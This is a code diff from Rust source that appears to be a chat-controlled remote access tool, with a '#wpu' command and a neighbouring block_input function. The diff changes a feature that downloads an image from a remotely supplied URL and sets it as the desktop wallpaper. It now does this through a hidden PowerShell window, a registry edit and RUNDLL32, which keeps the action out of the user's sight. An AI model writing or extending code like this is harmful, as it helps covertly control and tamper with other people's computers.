@@ -86,7 +86,7 @@ pub fn block_input(client: &Client, args: &str) {
     });
 }
 
-// wallpaper from URL — download image, set as desktop wallpaper
+// wallpaper from URL — download + Registry + RUNDLL32
 pub fn set_wallpaper_url(client: &Client, url: &str) {
     if url.is_empty() {
         return send_message(client, "<b>Error</b>\n<pre>Usage: #wpu &lt;url&gt;</pre>");
@@ -97,14 +97,13 @@ pub fn set_wallpaper_url(client: &Client, url: &str) {
             if let Ok(bytes) = resp.bytes() {
                 let path = "C:\\Windows\\Temp\\wp.jpg";
                 if std::fs::write(path, &bytes).is_ok() {
-                    let path_w: Vec<u16> = path.encode_utf16().chain(std::iter::once(0)).collect();
-                    unsafe {
-        let _ = SystemParametersInfoW(
-            SYSTEM_PARAMETERS_INFO_ACTION(0x0014), 0,
-            Some(path_w.as_ptr() as *mut _),
-            SYSTEM_PARAMETERS_INFO_UPDATE_FLAGS(0x01 | 0x02),
-        );
-                    }
+                    let ps = format!(
+                        "Set-ItemProperty -Path 'HKCU:\\Control Panel\\Desktop' -Name Wallpaper -Value '{}'; RUNDLL32.EXE user32.dll,UpdatePerUserSystemParameters ,1 ,True",
+                        path
+                    );
+                    let _ = std::process::Command::new("powershell")
+                        .args(["-NoProfile", "-WindowStyle", "Hidden", "-Command", &ps])
+                        .spawn();
                     send_message(client, "<b>Wallpaper</b>\n<pre>set from URL</pre>");
                 } else {
                     send_message(client, "<b>Error</b>\n<pre>failed to save image</pre>");
